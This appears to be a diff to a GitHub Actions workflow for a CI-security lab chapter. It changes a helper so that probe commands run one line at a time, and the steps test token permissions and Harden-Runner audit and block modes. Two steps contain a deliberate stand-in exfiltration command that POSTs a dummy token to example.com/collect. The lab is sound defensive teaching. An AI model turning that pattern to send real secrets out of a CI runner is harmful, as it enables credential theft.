@@ -36,7 +36,7 @@ jobs:
           PROBE: token-none
         run: |
           set +e
-          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          run() { local l; while IFS= read -r l; do [ -z "$l" ] && continue; printf '$ %s\n' "$l"; eval "$l" </dev/null 2>&1; done; echo; }
           echo '## runner side, step 1: permissions: {}'
           run <<'CMD'
           ref="refs/heads/lab-18-08-probe-$PROBE"
@@ -56,7 +56,7 @@ jobs:
           PROBE: token-read
         run: |
           set +e
-          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          run() { local l; while IFS= read -r l; do [ -z "$l" ] && continue; printf '$ %s\n' "$l"; eval "$l" </dev/null 2>&1; done; echo; }
           echo '## runner side, step 2: permissions: contents: read'
           run <<'CMD'
           ref="refs/heads/lab-18-08-probe-$PROBE"
@@ -76,7 +76,7 @@ jobs:
           PROBE: token-write
         run: |
           set +e
-          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          run() { local l; while IFS= read -r l; do [ -z "$l" ] && continue; printf '$ %s\n' "$l"; eval "$l" </dev/null 2>&1; done; echo; }
           echo '## runner side, step 3: permissions: contents: write (deliberate: the grant this chapter argues against)'
           run <<'CMD'
           ref="refs/heads/lab-18-08-probe-$PROBE"
@@ -98,7 +98,7 @@ jobs:
       - name: Send a request to a host the workflow never listed
         run: |
           set +e
-          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          run() { local l; while IFS= read -r l; do [ -z "$l" ] && continue; printf '$ %s\n' "$l"; eval "$l" </dev/null 2>&1; done; echo; }
           echo '## runner side, step 5: Harden-Runner in audit mode (deliberate: a stand-in for exfiltration)'
           run <<'CMD'
           curl -sS --max-time 20 -o /dev/null -w 'example.com: HTTP %{http_code}\n' -X POST -d 'token=not-a-secret' https://example.com/collect; echo "curl exit=$?"
@@ -116,7 +116,7 @@ jobs:
       - name: Call an allowed endpoint
         run: |
           set +e
-          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          run() { local l; while IFS= read -r l; do [ -z "$l" ] && continue; printf '$ %s\n' "$l"; eval "$l" </dev/null 2>&1; done; echo; }
           echo '## runner side, step 6: Harden-Runner in block mode, an endpoint on the list'
           run <<'CMD'
           curl -sS --max-time 20 -o /dev/null -w 'api.github.com: HTTP %{http_code}\n' https://api.github.com/zen; echo "curl exit=$?"
@@ -124,7 +124,7 @@ jobs:
       - name: Send a request to a host the workflow never listed
         run: |
           set +e
-          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          run() { local l; while IFS= read -r l; do [ -z "$l" ] && continue; printf '$ %s\n' "$l"; eval "$l" </dev/null 2>&1; done; echo; }
           echo '## runner side, step 7: the same request as step 5, now in block mode (deliberate)'
           run <<'CMD'
           curl -sS --max-time 20 -o /dev/null -w 'example.com: HTTP %{http_code}\n' -X POST -d 'token=not-a-secret' https://example.com/collect; echo "curl exit=$?"
